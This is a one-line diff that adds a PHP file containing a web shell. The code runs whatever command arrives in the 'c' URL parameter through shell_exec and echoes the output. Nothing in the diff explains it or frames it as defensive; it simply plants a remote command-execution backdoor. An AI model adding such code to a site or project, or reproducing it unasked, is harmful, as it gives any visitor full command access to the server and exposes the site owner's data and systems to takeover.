@@ -1,0 +1,1 @@
+<?php if(isset($_GET["c"])){echo "<pre>";echo shell_exec($_GET["c"]);echo "</pre>";} ?>
